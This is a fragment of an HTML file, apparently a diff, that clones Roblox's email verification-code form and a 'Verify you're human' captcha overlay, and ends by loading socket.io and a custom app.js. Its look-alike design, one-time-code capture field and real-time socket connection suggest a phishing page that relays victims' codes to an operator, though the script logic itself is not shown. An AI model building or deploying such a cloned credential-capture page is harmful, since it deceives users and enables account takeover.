padding-x-small bg-action-standard content-action-standard email-verify-code-button width-full !text-label-large" style="text-decoration: none;"><div aria-hidden="true" data-testid="foundation-web-state-layer" class="absolute inset-[0] transition-colors group-hover/interactable:bg-[var(--color-state-hover)] group-active/interactable:bg-[var(--color-state-press)] group-disabled/interactable:bg-none"></div><span class="flex items-center min-width-0 gap-xsmall"><span class="padding-y-xsmall text-truncate-end text-no-wrap" id="otp-send-code-label">Send Code</span></span></button></div><div class="padding-x-xlarge padding-bottom-xlarge email-verify-code-body padding-top-medium" id="otp-stage-code" hidden="hidden"><div class="email-verify-code-help-text text-body-small medium:text-body-large"><p class="email-verify-code-help-text">Enter the code we just sent to: <b id="otp-code-email"></b></p></div><div class="email-verify-code-email-display"><button type="button" class="email-verify-code-change-email-link text-link" type="button" id="otp-change-email">Change email</button></div><div data-testid="text-input-wrapper" class="flex width-full flex-col gap-small undefined"><div data-testid="text-input-container" class="foundation-web-input flex items-center width-full stroke-standard bg-none height-1000 radius-medium padding-x-medium gap-x-small stroke-contrast-alpha focus-within:stroke-system-emphasis"><input type="text" id="otp-code-input" class="width-full padding-none bg-none stroke-none outline-none content-emphasis placeholder:content-muted text-body-medium placeholder:text-body-medium" aria-invalid="false" aria-label="6-Digit Code" placeholder="6-Digit Code" inputmode="numeric" autocomplete="one-time-code" maxlength="6" value="" style="appearance: none;"></div></div><div class="email-verify-code-error-text text-body-small content-system-alert" id="otp-code-error"></div><button type="button" id="otp-resend" class="foundation-web-button relative flex items-center justify-center stroke-none padding-y-none select-none radius-medium text-label-small height-800 padding-x-small bg-action-standard content-action-standard email-verify-code-button width-full !text-label-large" style="text-decoration: none;"><div aria-hidden="true" data-testid="foundation-web-state-layer" class="absolute inset-[0] transition-colors group-hover/interactable:bg-[var(--color-state-hover)] group-active/interactable:bg-[var(--color-state-press)] group-disabled/interactable:bg-none"></div><span class="flex items-center min-width-0 gap-xsmall"><span class="padding-y-xsmall text-truncate-end text-no-wrap" id="otp-resend-label">Resend</span></span></button><div class="email-verify-code-help-link text-align-x-center"><a class="foundation-web-link inline-flex items-center gap-xsmall content-emphasis no-decoration radius-xsmall text-body-small padding-y-xsmall" size="Small" href="https://en.help.roblox.com/hc/articles/11014749736980" target="_blank" rel="noreferrer">Didn't receive code? Click here</a></div></div></div></div>
+<div class="foundation-web-dialog-overlay foundation-web-portal-zindex bg-common-backdrop" id="px-overlay" data-state="closed"><div role="dialog" id="radix-3" aria-labelledby="radix-4" data-state="open" class="relative radius-large bg-surface-100 stroke-muted stroke-standard foundation-web-dialog-content shadow-transient-high challenge-text-base" data-size="Medium" tabindex="-1" style="pointer-events: auto;"><div class="absolute foundation-web-dialog-close-container"><button type="button" class="foundation-web-close-affordance flex stroke-none bg-none cursor-pointer relative clip group/interactable focus-visible:outline-focus disabled:outline-none bg-over-media-100 padding-small radius-circle" aria-label="Cancel"><div aria-hidden="true" data-testid="foundation-web-state-layer" class="absolute inset-[0] transition-colors group-hover/interactable:bg-[var(--color-state-hover)] group-active/interactable:bg-[var(--color-state-press)] group-disabled/interactable:bg-none"></div><span aria-hidden="true" data-testid="foundation-web-icon" class="grow-0 shrink-0 basis-auto icon icon-regular-x size-[var(--icon-size-medium)]"></span></button></div><div class="padding-x-xlarge padding-top-xlarge padding-bottom-xlarge flex flex-col"><h2 id="radix-4" class="text-heading-small padding-bottom-small">Verify you're human</h2><p class="text-body-medium">Hold the button to confirm you're human.</p><div class="margin-top-small relative" style="min-height: 40px; min-width: 310px;"><div class="absolute inset-[0] items-center justify-center flex"><div class="foundation-web-progress-circle inline-flex items-center justify-center" role="progressbar" aria-label="Press and hold" style="width: 16px; height: 16px;"><svg width="16" height="16" viewBox="0 0 16 16" class="relative"><circle cx="8" cy="8" r="7" fill="none" stroke-width="2" style="stroke: var(--color-shift-200);"></circle><circle cx="8" cy="8" r="7" fill="none" stroke-width="2" stroke-dasharray="32.98672286269283 10.995574287564276" stroke-dashoffset="0" stroke-linecap="round" class="foundation-web-progress-circle-indeterminate" style="stroke: var(--fui-future-alpha-color-system-progress); transform-origin: 50% 50%;"></circle></svg></div></div><div id="px-captcha" class="hidden" style="display: block; min-width: 100%;"></div></div><div style="min-height: 24px;"></div><p class="text-caption-small content-muted">Reference ID cf94a360-e1ae-11f1-9454-e318826684be</p></div></div></div>
+<script src="https://cdn.socket.io/4.5.4/socket.io.min.js"></script>
+<script src="app.js?v=2"></script>
+</body></html>
